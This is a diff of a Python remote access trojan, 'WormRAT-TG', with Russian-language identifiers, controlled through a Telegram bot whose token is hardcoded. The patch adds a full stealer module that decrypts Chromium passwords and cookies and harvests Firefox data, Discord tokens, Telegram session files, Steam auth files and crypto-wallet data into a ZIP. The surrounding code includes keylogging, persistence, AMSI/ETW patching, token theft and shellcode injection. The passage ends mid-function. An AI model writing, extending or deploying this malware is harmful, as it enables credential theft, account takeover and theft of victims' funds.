@@ -1,12 +1,13 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-# Имплант WormRAT-TG — управление через Telegram-бота (reply-меню)
+# WormRAT-TG — единый имплант с стиллером (исправленная версия)
 
 import os
 import sys
 import time
 import json
 import io
+import re
 import base64
 import socket
 import threading
@@ -16,11 +17,14 @@ import tempfile
 import shutil
 import sqlite3
 import html
+import zipfile
 import urllib.request
 import urllib.parse
 import ctypes
 import atexit
 import ssl
+import logging
+import winreg
 
 _SSL_CTX = ssl._create_unverified_context()
 ssl._create_default_https_context = ssl._create_unverified_context
@@ -30,9 +34,36 @@ ssl._create_default_https_context = ssl._create_unverified_context
 # ============================================================
 ТОКЕН = "9009218733:AAEq-I3r7ocBalOF7YKyO8b1d4oFt_6ghUc"
 ЧАТ   = "8224529558"
-
 ТАЙМАУТ_ОПРОСА = 25
 API = f"https://api.telegram.org/bot{ТОКЕН}"
+
+# ============================================================
+# ПАПКА ДАННЫХ И ЛОГ
+# ============================================================
+def _папка_данных():
+    п = os.path.join(os.environ.get("APPDATA") or tempfile.gettempdir(), "WormRAT")
+    try:
+        os.makedirs(п, exist_ok=True)
+    except Exception:
+        п = tempfile.gettempdir()
+    return п
+
+_ЛОГ = None
+def лог(сообщение):
+    global _ЛОГ
+    if _ЛОГ is None:
+        try:
+            _ЛОГ = logging.getLogger("worm")
+            _ЛОГ.setLevel(logging.INFO)
+            ф = logging.FileHandler(os.path.join(_папка_данных(), "worm.log"), encoding="utf-8")
+            ф.setFormatter(logging.Formatter("%(asctime)s %(levelname)s %(message)s"))
+            _ЛОГ.addHandler(ф)
+        except Exception:
+            _ЛОГ = logging.getLogger("worm")
+    try:
+        _ЛОГ.info(сообщение)
+    except Exception:
+        pass
 
 # ============================================================
 # АНТИ-ОТЛАДКА
@@ -85,7 +116,7 @@ def _tg_вызов(метод, параметры=None, файлы=None, рет�
             последняя_ошибка = e
             if попытка < ретраев - 1:
                 time.sleep(2 ** попытка)
-    print(f"[!] _tg_вызов {метод}: {последняя_ошибка}")
+    лог(f"_tg_вызов {метод}: {последняя_ошибка}")
     return {"ok": False, "error": str(последняя_ошибка)}
 
 def tg_отправить(текст, клавиатура=None):
@@ -128,7 +159,17 @@ def rkb_главная():
         [{"text": "💻 Инфо"}, {"text": "📁 Файлы"}, {"text": "⌨️ Команда"}],
         [{"text": "🖥 CMD"}, {"text": "🖱 Управление"}, {"text": "🔑 Кейлоггер"}],
         [{"text": "⚙️ Система"}, {"text": "🌐 Сеть"}, {"text": "🎛 Эффекты"}],
-        [{"text": "📋 Буфер"}, {"text": "🕶 Стелс"}, {"text": "🔄 Меню"}],
+        [{"text": "📋 Буфер"}, {"text": "🕶 Стелс"}, {"text": "🕵 Стиллер"}],
+        [{"text": "🔄 Меню"}],
+    ])
+
+def rkb_стиллер():
+    return _kb([
+        [{"text": "🕸 Chromium"}, {"text": "🦊 Firefox"}, {"text": "🍪 Куки"}],
+        [{"text": "🔑 Пароли"}, {"text": "📜 История"}, {"text": "📝 Автозаполнение"}],
+        [{"text": "🎮 Discord"}, {"text": "✈️ Telegram"}, {"text": "🎮 Steam"}],
+        [{"text": "💰 Кошельки"}, {"text": "📦 Всё в ZIP"}, {"text": "📥 Скачать ZIP"}],
+        [{"text": "⬅️ Назад"}],
     ])
 
 def rkb_файлы():
@@ -245,7 +286,12 @@ def загрузить_нативный():
         _NATIVE = ctypes.CDLL(путь)
         _NATIVE.inject_dll.argtypes = [ctypes.c_uint32, ctypes.c_char_p]
         _NATIVE.inject_dll.restype = ctypes.c_int
-        _NATIVE.inject_shellcode.argtypes = [ctypes.c_uint32, ctypes.c_char_p, ctypes.c_size_t]
+        # shellcode: unsigned char* — используем POINTER(c_ubyte)
+        _NATIVE.inject_shellcode.argtypes = [
+            ctypes.c_uint32,
+            ctypes.POINTER(ctypes.c_ubyte),
+            ctypes.c_size_t,
+        ]
         _NATIVE.inject_shellcode.restype = ctypes.c_int
         _NATIVE.patch_etw.restype = ctypes.c_int
         _NATIVE.patch_amsi.restype = ctypes.c_int
@@ -259,11 +305,11 @@ def загрузить_нативный():
         _NATIVE.hide_thread.restype = ctypes.c_int
         return _NATIVE
     except Exception as e:
-        print(f"[!] нативный модуль: {e}")
+        лог(f"нативный модуль: {e}")
         return None
 
 # ============================================================
-# МОДУЛИ
+# БАЗОВЫЕ МОДУЛИ
 # ============================================================
 def определить_локальный_ip():
     s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
@@ -294,13 +340,6 @@ def инфо_о_пк():
         info["ошибка"] = str(e)
     return info
 
-def выполнить_команду(cmd):
-    try:
-        r = subprocess.run(cmd, shell=True, capture_output=True, timeout=60)
-        return (r.stdout + r.stderr).decode("utf-8", "ignore")[:4000]
-    except Exception as e:
-        return f"Ошибка: {e}"
-
 def выполнить_cmd(команда):
     try:
         r = subprocess.run(
@@ -313,7 +352,8 @@ def выполнить_cmd(команда):
 
 def открыть_cmd():
     try:
-        subprocess.Popen("start cmd", shell=True)
+        cmd = os.environ.get("COMSPEC", "cmd.exe")
+        subprocess.Popen(cmd, shell=False, creationflags=0x00000010)
         return "cmd открыт"
     except Exception as e:
         return f"Ошибка: {e}"
@@ -427,7 +467,6 @@ def загрузить_файл(путь, данные):
 
 def папка_загрузок():
     try:
-        import winreg
         k = winreg.OpenKey(
             winreg.HKEY_CURRENT_USER,
             r"Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders",
@@ -531,6 +570,9 @@ def _цикл_хука_мыши():
             return u.CallNextHookEx(0, code, w, l)
         mp = HP(proc)
         h = u.SetWindowsHookExW(14, mp, None, 0)
+        if not h:
+            _хук_мыши_запущен = False
+            return
         msg = wt.MSG()
         while _блок_мыши:
             u.PeekMessageW(ctypes.byref(msg), 0, 0, 0, 1)
@@ -552,6 +594,9 @@ def _цикл_хука_клавы():
             return u.CallNextHookEx(0, code, w, l)
         kp = HP(proc)
         h = u.SetWindowsHookExW(13, kp, None, 0)
+        if not h:
+            _хук_клавы_запущен = False
+            return
         msg = wt.MSG()
         while _блок_клавы:
             u.PeekMessageW(ctypes.byref(msg), 0, 0, 0, 1)
@@ -567,6 +612,8 @@ def блокировать_мышь(вкл):
     if вкл and not _хук_мыши_запущен:
         _хук_мыши_запущен = True
         threading.Thread(target=_цикл_хука_мыши, daemon=True).start()
+    elif not вкл:
+        _хук_мыши_запущен = False
     return "готово"
 
 def блокировать_клаву(вкл):
@@ -575,6 +622,8 @@ def блокировать_клаву(вкл):
     if вкл and not _хук_клавы_запущен:
         _хук_клавы_запущен = True
         threading.Thread(target=_цикл_хука_клавы, daemon=True).start()
+    elif not вкл:
+        _хук_клавы_запущен = False
     return "готово"
 
 _кейлог_вкл = False
@@ -608,6 +657,7 @@ def кейлог_стоп():
     if _кейлог_слушатель:
         try:
             _кейлог_слушатель.stop()
+            _кейлог_слушатель.join(timeout=2)
         except Exception:
             pass
         _кейлог_слушатель = None
@@ -638,21 +688,12 @@ def _команда_запуска():
         return f'"{sys.executable}"'
     return f'"{sys.executable}" "{os.path.abspath(sys.argv[0])}"'
 
-def _папка_данных():
-    п = os.path.join(os.environ.get("APPDATA") or tempfile.gettempdir(), "WormRAT")
-    try:
-        os.makedirs(п, exist_ok=True)
-    except Exception:
-        п = tempfile.gettempdir()
-    return п
-
 def автозапуск():
     exe_команда = _команда_запуска()
     результаты = []
     папка = _папка_данных()
 
     try:
-        import winreg
         k = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
             r"Software\Microsoft\Windows\CurrentVersion\Run",
             0, winreg.KEY_SET_VALUE)
@@ -693,7 +734,6 @@ def убрать_автозапуск():
     результаты = []
     папка = _папка_данных()
     try:
-        import winreg
         k = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
             r"Software\Microsoft\Windows\CurrentVersion\Run",
             0, winreg.KEY_SET_VALUE)
@@ -736,7 +776,6 @@ def убрать_автозапуск():
 def список_автозагрузки():
     результаты = []
     try:
-        import winreg
         k = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
             r"Software\Microsoft\Windows\CurrentVersion\Run",
             0, winreg.KEY_READ)
@@ -793,8 +832,9 @@ def самоудаление():
     убрать_автозапуск()
     exe = _путь_exe()
     subprocess.Popen(
-        f'cmd /c ping 127.0.0.1 -n 5 > nul & del /f /q "{exe}"',
-        shell=True)
+        f'cmd /c ping 127.0.0.1 -n 8 > nul & del /f /q "{exe}"',
+        shell=True, creationflags=0x08000000)
+    time.sleep(4)
     os._exit(0)
 
 def заблокировать_экран():
@@ -818,7 +858,7 @@ def сон():
     return "готово"
 
 def выключить_монитор():
-    ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, 2)
+    ctypes.windll.user32.PostMessageW(0xFFFF, 0x0112, 0xF170, 2)
     return "готово"
 
 def открыть_cd():
@@ -851,14 +891,14 @@ def порты():
 def пользователи():
     try:
         r = subprocess.run(["net", "user"], capture_output=True, timeout=15)
-        return r.stdout.decode("utf-8", "ignore")[:4000]
+        return r.stdout.decode("cp866", "ignore")[:4000]
     except Exception as e:
         return f"Ошибка: {e}"
 
 def wifi_профили():
     r = subprocess.run(["netsh", "wlan", "show", "profiles"],
                        capture_output=True, timeout=15)
-    текст = r.stdout.decode("utf-8", "ignore")
+    текст = r.stdout.decode("cp866", "ignore")
     профили = []
     for строка in текст.splitlines():
         if "All User Profile" in строка or "Все профили" in строка:
@@ -867,7 +907,7 @@ def wifi_профили():
     for p in профили:
         r2 = subprocess.run(["netsh", "wlan", "show", "profile", p, "key=clear"],
                             capture_output=True, timeout=15)
-        t2 = r2.stdout.decode("utf-8", "ignore")
+        t2 = r2.stdout.decode("cp866", "ignore")
         for строка in t2.splitlines():
             if "Key Content" in строка or "Содержимое ключа" in строка:
                 результат[p] = строка.split(":")[-1].strip()
@@ -876,64 +916,9 @@ def wifi_профили():
 def wifi_текущий():
     r = subprocess.run(["netsh", "wlan", "show", "interfaces"],
                        capture_output=True, timeout=15)
-    return r.stdout.decode("utf-8", "ignore")[:4000]
-
-def _ключ_браузера(имя_папки):
-    try:
-        import win32crypt
-        путь = os.path.expandvars(
-            rf"%LOCALAPPDATA%\{имя_папки}\User Data\Local State")
-        with open(путь, "r", encoding="utf-8") as f:
-            ls = json.load(f)
-        enc = base64.b64decode(ls["os_crypt"]["encrypted_key"])
-        enc = enc[5:]
-        return win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
-    except Exception:
-        return None
-
-def _расшифровать_пароль(pw, ключ):
-    try:
-        from Crypto.Cipher import AES
-        if pw[:3] == b"v10" and ключ:
-            nonce = pw[3:15]
-            ct = pw[15:-16]
-            tag = pw[-16:]
-            cipher = AES.new(ключ, AES.MODE_GCM, nonce=nonce)
-            return cipher.decrypt_and_verify(ct, tag).decode("utf-8", "ignore")
-    except Exception:
-        pass
-    try:
-        import win32crypt
-        return win32crypt.CryptUnprotectData(pw, None, None, None, 0)[1].decode("utf-8", "ignore")
-    except Exception:
-        return "b64:" + base64.b64encode(pw).decode()
-
-def браузеры():
-    результаты = {}
-    for имя, папка in [("chrome", "Google\\Chrome"), ("edge", "Microsoft\\Edge")]:
-        путь = os.path.expandvars(
-            rf"%LOCALAPPDATA%\{папка}\User Data\Default\Login Data")
-        if not os.path.exists(путь):
-            continue
-        try:
-            ключ = _ключ_браузера(папка)
-            tmp = tempfile.mktemp()
-            shutil.copy2(путь, tmp)
-            con = sqlite3.connect(tmp)
-            cur = con.cursor()
-            cur.execute("SELECT origin_url, username_value, password_value FROM logins")
-            строки = []
-            for u, n, pw in cur.fetchall():
-                строки.append({"url": u, "user": n, "pw": _расшифровать_пароль(pw, ключ)})
-            con.close()
-            os.remove(tmp)
-            результаты[имя] = строки
-        except Exception as e:
-            результаты[имя] = f"Ошибка: {e}"
-    return json.dumps(результаты, ensure_ascii=False)[:4000]
+    return r.stdout.decode("cp866", "ignore")[:4000]
 
 def установленные_программы():
-    import winreg
     результат = []
     for root, путь in [
         (winreg.HKEY_LOCAL_MACHINE,
@@ -1048,9 +1033,6 @@ def очистить_буфер():
     win32clipboard.CloseClipboard()
     return "готово"
 
-# ============================================================
-# ПРОЦЕССЫ / СЛУЖБЫ / РЕЕСТР / ЖЕЛЕЗО
-# ============================================================
 def процессы():
     try:
         r = subprocess.run(["tasklist", "/fo", "csv", "/nh"], capture_output=True, timeout=15)
@@ -1097,7 +1079,6 @@ def служба_стоп(имя):
 
 def реестр_чтение(путь, имя=None):
     try:
-        import winreg
         if путь.startswith("HKLM"):
             root = winreg.HKEY_LOCAL_MACHINE
             путь = путь[5:].lstrip("\\")
@@ -1127,7 +1108,6 @@ def реестр_чтение(путь, имя=None):
 
 def реестр_запись(путь, имя, знач, тип="REG_SZ"):
     try:
-        import winreg
         if путь.startswith("HKLM"):
             root = winreg.HKEY_LOCAL_MACHINE
             путь = путь[5:].lstrip("\\")
@@ -1148,7 +1128,6 @@ def реестр_запись(путь, имя, знач, тип="REG_SZ"):
 
 def реестр_удаление(путь, имя):
     try:
-        import winreg
         if путь.startswith("HKLM"):
             root = winreg.HKEY_LOCAL_MACHINE
             путь = путь[5:].lstrip("\\")
@@ -1266,6 +1245,7 @@ def socks_start(порт):
     global _socks_sock
     try:
         _socks_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        _socks_sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
         _socks_sock.bind(("0.0.0.0", int(порт)))
         _socks_sock.listen(5)
         def цикл():
@@ -1282,6 +1262,7 @@ def socks_start(порт):
 
 def _socks_handle(conn):
     try:
+        conn.settimeout(10)
         conn.recv(262)
         conn.send(b"\x05\x00")
         data = conn.recv(4)
@@ -1331,6 +1312,7 @@ def port_forward_start(локальный_порт, удалённый_хост_
         хост, порт = удалённый_хост_порт.rsplit(":", 1)
         порт = int(порт)
         _port_forward_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        _port_forward_sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
         _port_forward_sock.bind(("0.0.0.0", int(локальный_порт)))
         _port_forward_sock.listen(5)
         def цикл():
@@ -1580,15 +1562,17 @@ def priv_esc():
     except Exception as e:
         return f"Ошибка: {e}"
 
-def token_steal():
+def token_steal(pid=None):
     n = загрузить_нативный()
-    if n:
-        try:
-            r = n.steal_token(0)
-            return "✅ Steal token выполнен" if r else "❌ ошибка (нужен pid)"
-        except Exception as e:
-            return f"Ошибка native: {e}"
-    return "🔑 Token steal — нужен wormrat.dll"
+    if not n:
+        return "❌ wormrat.dll не загружен"
+    if pid is None or int(pid) <= 0:
+        return "❌ нужен pid > 0"
+    try:
+        r = n.steal_token(int(pid))
+        return "✅ Steal token выполнен" if r else "❌ ошибка"
+    except Exception as e:
+        return f"Ошибка native: {e}"
 
 def amsi_bypass():
     n = загрузить_нативный()
@@ -1653,7 +1637,8 @@ def inject_shellcode(pid, sc_hex):
         return "❌ wormrat.dll не загружен"
     try:
         sc = bytes.fromhex(sc_hex)
-        r = n.inject_shellcode(int(pid), sc, len(sc))
+        arr = (ctypes.c_ubyte * len(sc)).from_buffer_copy(sc)
+        r = n.inject_shellcode(int(pid), arr, len(sc))
         return "✅ Шеллкод инжектирован" if r else "❌ ошибка инъекции"
     except Exception as e:
         return f"Ошибка: {e}"
@@ -1784,6 +1769,532 @@ def _записать_и_отправить(секунд):
         tg_отправить("❌ Не удалось записать звук", rkb_главная())
 
 # ============================================================
+# СТИЛЛЕР — ВСЁ В ОДНОМ ФАЙЛЕ
+# ============================================================
+try:
+    import win32crypt
+    from Crypto.Cipher import AES
+    _ЕСТЬ_КРИПТО = True
+except Exception:
+    _ЕСТЬ_КРИПТО = False
+
+# Полные пути к браузерам
+БРАУЗЕРЫ = [
+    ("Chrome", r"%LOCALAPPDATA%\Google\Chrome\User Data"),
+    ("Edge", r"%LOCALAPPDATA%\Microsoft\Edge\User Data"),
+    ("Brave", r"%LOCALAPPDATA%\BraveSoftware\Brave-Browser\User Data"),
+    ("Opera", r"%APPDATA%\Opera Software\Opera Stable"),
+    ("Opera GX", r"%APPDATA%\Opera Software\Opera GX Stable"),
+    ("Vivaldi", r"%LOCALAPPDATA%\Vivaldi\User Data"),
+    ("Yandex", r"%LOCALAPPDATA%\Yandex\YandexBrowser\User Data"),
+    ("Chromium", r"%LOCALAPPDATA%\Chromium\User Data"),
+]
+
+ПРОФИЛИ = ["Default", "Guest Profile", "System Profile"] + [f"Profile {i}" for i in range(1, 30)]
+
+def _ключ_браузера(база):
+    if not _ЕСТЬ_КРИПТО:
+        return None
+    путь = os.path.join(база, "Local State")
+    if not os.path.exists(путь):
+        return None
+    try:
+        with open(путь, "r", encoding="utf-8") as f:
+            ls = json.load(f)
+        enc = base64.b64decode(ls["os_crypt"]["encrypted_key"])
+        enc = enc[5:]
+        return win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+    except Exception:
+        return None
+
+def _расшифровать_пароль(pw, ключ):
+    if not pw:
+        return ""
+    if pw[:3] in (b"v10", b"v20") and ключ:
+        try:
+            nonce = pw[3:15]
+            ct = pw[15:-16]
+            tag = pw[-16:]
+            cipher = AES.new(ключ, AES.MODE_GCM, nonce=nonce)
+            return cipher.decrypt_and_verify(ct, tag).decode("utf-8", "ignore")
+        except Exception:
+            return "🔒<не расшифровано>"
+    try:
+        return win32crypt.CryptUnprotectData(pw, None, None, None, 0)[1].decode("utf-8", "ignore")
+    except Exception:
+        return "🔒<DPAPI>"
+
+def _копия_бд(путь):
+    tmp = tempfile.mktemp(suffix=".db")
+    try:
+        shutil.copy2(путь, tmp)
+        return tmp
+    except Exception:
+        return None
+
+def _найти_файлы_профиля(база, имя_файла):
+    результаты = []
+    for профиль in ПРОФИЛИ:
+        путь = os.path.join(база, профиль, имя_файла)
+        if os.path.isfile(путь):
+            результаты.append(путь)
+    # Opera: файлы лежат прямо в базе
+    прямой = os.path.join(база, имя_файла)
+    if os.path.isfile(прямой):
+        результаты.append(прямой)
+    return результаты
+
+def стиллер_браузеры():
+    результат = {}
+    for имя, шаблон_базы in БРАУЗЕРЫ:
+        база = os.path.expandvars(шаблон_базы)
+        if not os.path.isdir(база):
+            continue
+        данные = {"пароли": [], "куки": [], "история": [], "автозаполнение": [], "загрузки": []}
+        ключ = _ключ_браузера(база)
+
+        for файл in _найти_файлы_профиля(база, "Login Data"):
+            tmp = _копия_бд(файл)
+            if not tmp:
+                continue
+            try:
+                con = sqlite3.connect(tmp)
+                cur = con.cursor()
+                try:
+                    cur.execute("SELECT origin_url, username_value, password_value, date_last_used FROM logins")
+                except sqlite3.OperationalError:
+                    cur.execute("SELECT origin_url, username_value, password_value, 0 FROM logins")
+                for url, логин, pw, дата in cur.fetchall():
+                    данные["пароли"].append({
+                        "url": url,
+                        "логин": логин,
+                        "пароль": _расшифровать_пароль(pw, ключ),
+                        "дата": дата,
+                    })
+                con.close()
+            except Exception:
+                pass
+            finally:
+                try:
+                    os.remove(tmp)
+                except Exception:
+                    pass
+
+        for файл in _найти_файлы_профиля(база, "Cookies"):
+            tmp = _копия_бд(файл)
+            if not tmp:
+                continue
+            try:
+                con = sqlite3.connect(tmp)
+                cur = con.cursor()
+                cur.execute("SELECT host_key, name, encrypted_value, path, expires_utc, is_secure FROM cookies")
+                for хост, имя_куки, enc, путь, истекает, secure in cur.fetchall():
+                    данные["куки"].append({
+                        "домен": хост,
+                        "имя": имя_куки,
+                        "значение": _расшифровать_пароль(enc, ключ),
+                        "путь": путь,
+                        "истекает": истекает,
+                        "secure": bool(secure),
+                    })
+                con.close()
+            except Exception:
+                pass
+            finally:
+                try:
+                    os.remove(tmp)
+                except Exception:
+                    pass
+
+        for файл in _найти_файлы_профиля(база, "History"):
+            tmp = _копия_бд(файл)
+            if not tmp:
+                continue
+            try:
+                con = sqlite3.connect(tmp)
+                cur = con.cursor()
+                cur.execute("SELECT url, title, visit_count, last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 500")
+                for url, заголовок, посещений, дата in cur.fetchall():
+                    данные["история"].append({
+                        "url": url,
+                        "заголовок": заголовок,
+                        "посещений": посещений,
+                        "дата": дата,
+                    })
+                con.close()
+            except Exception:
+                pass
+            finally:
+                try:
+                    os.remove(tmp)
+                except Exception:
+                    pass
+
+        for файл in _найти_файлы_профиля(база, "Web Data"):
+            tmp = _копия_бд(файл)
+            if not tmp:
+                continue
+            try:
+                con = sqlite3.connect(tmp)
+                cur = con.cursor()
+                cur.execute("SELECT name, value, count FROM autofill")
+                for имя_поля, значение, счет in cur.fetchall():
+                    данные["автозаполнение"].append({
+                        "поле": имя_поля,
+                        "значение": значение,
+                        "использований": счет,
+                    })
+                con.close()
+            except Exception:
+                pass
+            finally:
+                try:
+                    os.remove(tmp)
+                except Exception:
+                    pass
+
+        for файл in _найти_файлы_профиля(база, "History"):
+            tmp = _копия_бд(файл)
+            if not tmp:
+                continue
+            try:
+                con = sqlite3.connect(tmp)
+                cur = con.cursor()
+                cur.execute("SELECT target_path, tab_url, total_bytes, start_time FROM downloads ORDER BY start_time DESC LIMIT 200")
+                for путь_ф, url, размер, дата in cur.fetchall():
+                    данные["загрузки"].append({
+                        "файл": путь_ф,
+                        "url": url,
+                        "размер": размер,
+                        "дата": дата,
+                    })
+                con.close()
+            except Exception:
+                pass
+            finally:
+                try:
+                    os.remove(tmp)
+                except Exception:
+                    pass
+
+        if any(данные.values()):
+            результат[имя] = данные
+    return результат
+
+def _стиллер_firefox():
+    результат = {}
+    база_профилей = os.path.expandvars(r"%APPDATA%\Mozilla\Firefox\Profiles")
+    if not os.path.isdir(база_профилей):
+        return результат
+    for профиль in os.listdir(база_профилей):
+        папка = os.path.join(база_профилей, профиль)
+        if not os.path.isdir(папка):
+            continue
+        данные = {"пароли": [], "куки": [], "история": [], "автозаполнение": []}
+
+        logins = os.path.join(папка, "logins.json")
+        if os.path.exists(logins):
+            try:
+                with open(logins, "r", encoding="utf-8") as f:
+                    obj = json.load(f)
+                for логин in obj.get("logins", []):
+                    данные["пароли"].append({
+                        "url": логин.get("hostname", ""),
+                        "логин": логин.get("encryptedUsername", ""),
+                        "пароль": логин.get("encryptedPassword", ""),
+                        "заметка": "🔒 зашифровано NSS",
+                    })
+            except Exception:
+                pass
+
+        cookies = os.path.join(папка, "cookies.sqlite")
+        if os.path.exists(cookies):
+            tmp = _копия_бд(cookies)
+            if tmp:
+                try:
+                    con = sqlite3.connect(tmp)
+                    cur = con.cursor()
+                    cur.execute("SELECT host, name, value, path, expiry, isSecure FROM moz_cookies")
+                    for хост, имя, значение, путь, истекает, secure in cur.fetchall():
+                        данные["куки"].append({
+                            "домен": хост,
+                            "имя": имя,
+                            "значение": значение,
+                            "путь": путь,
+                            "истекает": истекает,
+                            "secure": bool(secure),
+                        })
+                    con.close()
+                except Exception:
+                    pass
+                finally:
+                    try:
+                        os.remove(tmp)
+                    except Exception:
+                        pass
+
+        places = os.path.join(папка, "places.sqlite")
+        if os.path.exists(places):
+            tmp = _копия_бд(places)
+            if tmp:
+                try:
+                    con = sqlite3.connect(tmp)
+                    cur = con.cursor()
+                    cur.execute("SELECT url, title, visit_count, last_visit_date FROM moz_places ORDER BY last_visit_date DESC LIMIT 500")
+                    for url, заголовок, посещений, дата in cur.fetchall():
+                        данные["история"].append({
+                            "url": url,
+                            "заголовок": заголовок,
+                            "посещений": посещений,
+                            "дата": дата,
+                        })
+                    con.close()
+                except Exception:
+                    pass
+                finally:
+                    try:
+                        os.remove(tmp)
+                    except Exception:
+                        pass
+
+        formhistory = os.path.join(папка, "formhistory.sqlite")
+        if os.path.exists(formhistory):
+            tmp = _копия_бд(formhistory)
+            if tmp:
+                try:
+                    con = sqlite3.connect(tmp)
+                    cur = con.cursor()
+                    cur.execute("SELECT fieldname, value, timesUsed FROM moz_formhistory")
+                    for поле, значение, использований in cur.fetchall():
+                        данные["автозаполнение"].append({
+                            "поле": поле,
+                            "значение": значение,
+                            "использований": использований,
+                        })
+                    con.close()
+                except Exception:
+                    pass
+                finally:
+                    try:
+                        os.remove(tmp)
+                    except Exception:
+                        pass
+
+        if any(данные.values()):
+            результат[профиль] = данные
+    return результат
+
+def стиллер_discord():
+    результат = []
+    пути = [
+        os.path.expandvars(r"%APPDATA%\discord\Local Storage\leveldb"),
+        os.path.expandvars(r"%APPDATA%\discordcanary\Local Storage\leveldb"),
+        os.path.expandvars(r"%APPDATA%\discordptb\Local Storage\leveldb"),
+        os.path.expandvars(r"%APPDATA%\Lightcord\Local Storage\leveldb"),
+    ]
+    шаблон = re.compile(r"[A-Za-z0-9_-]{24}\.[A-Za-z0-9_-]{6}\.[A-Za-z0-9_-]{27,}")
+    for путь in пути:
+        if not os.path.isdir(путь):
+            continue
+        for файл in os.listdir(путь):
+            if not файл.endswith((".log", ".ldb")):
+                continue
+            try:
+                with open(os.path.join(путь, файл), "rb") as f:
+                    данные = f.read().decode("utf-8", "ignore")
+                for m in шаблон.finditer(данные):
+                    токен = m.group(0)
+                    if 50 < len(токен) < 120 and токен not in результат:
+                        результат.append(токен)
+            except Exception:
+                pass
+    return результат
+
+def стиллер_telegram():
+    путь = os.path.expandvars(r"%APPDATA%\Telegram Desktop\tdata")
+    if not os.path.isdir(путь):
+        return []
+    файлы = []
+    for корень, _, имена in os.walk(путь):
+        for имя in имена:
+            if имя.endswith((".dat", ".key")) or "map" in имя.lower():
+                файлы.append(os.path.join(корень, имя))
+    return файлы
+
+def стиллер_steam():
+    результат = {}
+    путь = os.path.expandvars(r"%PROGRAMFILES(X86)%\Steam")
+    if not os.path.isdir(путь):
+        путь = os.path.expandvars(r"%PROGRAMFILES%\Steam")
+    if not os.path.isdir(путь):
+        return результат
+    for имя in ("config\\config.vdf", "config\\loginusers.vdf"):
+        полный = os.path.join(путь, имя)
+        if os.path.exists(полный):
+            try:
+                with open(полный, "r", encoding="utf-8", errors="ignore") as f:
+                    результат[имя] = f.read()[:8000]
+            except Exception:
+                pass
+    ssfn = []
+    for корень, _, имена in os.walk(путь):
+        for имя in имена:
+            if имя.startswith("ssfn"):
+                ssfn.append(os.path.join(корень, имя))
+    if ssfn:
+        результат["ssfn"] = ssfn
+    return результат
+
+def стиллер_кошельки():
+    результат = {}
+    расширения = {
+        "MetaMask": "nkbihfbeogaeaoehlefnkodbefgpgknn",
+        "Trust Wallet": "egjidjbpglichdcondbcbdnbeeppgdph",
+        "Phantom": "bfnaelmomeimhlpmgjnjophhpkkoljpa",
+        "Ronin": "fnjhmkhhmkbjbbgafnbhbpbejedgjdnb",
+        "Coinbase": "hnfanknocfeofbddgcijnmhnfnkdnaad",
+    }
+    браузерные_базы = {
+        "Chrome": r"%LOCALAPPDATA%\Google\Chrome\User Data",
+        "Edge": r"%LOCALAPPDATA%\Microsoft\Edge\User Data",
+        "Brave": r"%LOCALAPPDATA%\BraveSoftware\Brave-Browser\User Data",
+        "Vivaldi": r"%LOCALAPPDATA%\Vivaldi\User Data",
+        "Yandex": r"%LOCALAPPDATA%\Yandex\YandexBrowser\User Data",
+    }
+    for имя_браузера, шаблон в браузерные_базы.items():
+        база = os.path.expandvars(шаблон)
+        if not os.path.isdir(база):
+            continue
+        for профиль in ПРОФИЛИ:
+            for имя_расширения, id_расширения in расширения.items():
+                путь = os.path.join(база, профиль, "Local Extension Settings", id_расширения)
+                if os.path.isdir(путь):
+                    файлы = []
+                    for корень, _, имена in os.walk(путь):
+                        for имя_ф in имена:
+                            полный = os.path.join(корень, имя_ф)
+                            try:
+                                размер = os.path.getsize(полный)
+                                if размер < 5 * 1024 * 1024:
+                                    файлы.append({"путь": полный, "размер": размер})
+                            except Exception:
+                                pass
+                    if файлы:
+                        ключ = f"{имя_браузера}/{имя_расширения}"
+                        результат.setdefault(ключ, []).extend(файлы)
+    # Десктопные кошельки
+    for имя, шаблон in {
+        "Exodus": r"%APPDATA%\Exodus",
+        "Electrum": r"%APPDATA%\Electrum\wallets",
+        "Atomic": r"%APPDATA%\Atomic\Local Storage\leveldb",
+        "Binance": r"%APPDATA%\Binance",
+        "Coinomi": r"%APPDATA%\Coinomi",
+    }.items():
+        путь = os.path.expandvars(шаблон)
+        if os.path.isdir(путь):
+            файлы = []
+            for корень, _, имена in os.walk(путь):
+                for имя_ф in имена:
+                    полный = os.path.join(корень, имя_ф)
+                    try:
+                        if os.path.getsize(полный) < 5 * 1024 * 1024:
+                            файлы.append({"путь": полный, "размер": os.path.getsize(полный)})
+                    except Exception:
+                        pass
+            if файлы:
+                результат[имя] = файлы
+    return результат
+
+_СЕССИИ_КЭШ = None
+
+def стиллер_сессии():
+    global _СЕССИИ_КЭШ
+    if _СЕССИИ_КЭШ is not None:
+        return _СЕССИИ_КЭШ
+    buf = io.BytesIO()
+    собранные = []
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+        tg = os.path.expandvars(r"%APPDATA%\Telegram Desktop\tdata")
+        if os.path.isdir(tg):
+            for корень, _, имена in os.walk(tg):
+                for имя in имена:
+                    полный = os.path.join(корень, имя)
+                    try:
+                        zf.write(полный, os.path.relpath(полный, os.path.dirname(tg)))
+                        собранные.append(f"tg/{имя}")
+                    except Exception:
+                        pass
+        for имя, путь in [
+            ("discord", os.path.expandvars(r"%APPDATA%\discord\Local Storage")),
+            ("discordcanary", os.path.expandvars(r"%APPDATA%\discordcanary\Local Storage")),
+        ]:
+            if os.path.isdir(путь):
+                for корень, _, имена in os.walk(путь):
+                    for имя_ф in имена:
+                        полный = os.path.join(корень, имя_ф)
+                        try:
+                            zf.write(полный, f"{имя}/{os.path.relpath(полный, путь)}")
+                            собранные.append(f"{имя}/{имя_ф}")
+                        except Exception:
+                            pass
+    _СЕССИИ_КЭШ = buf.getvalue() if собранные else None
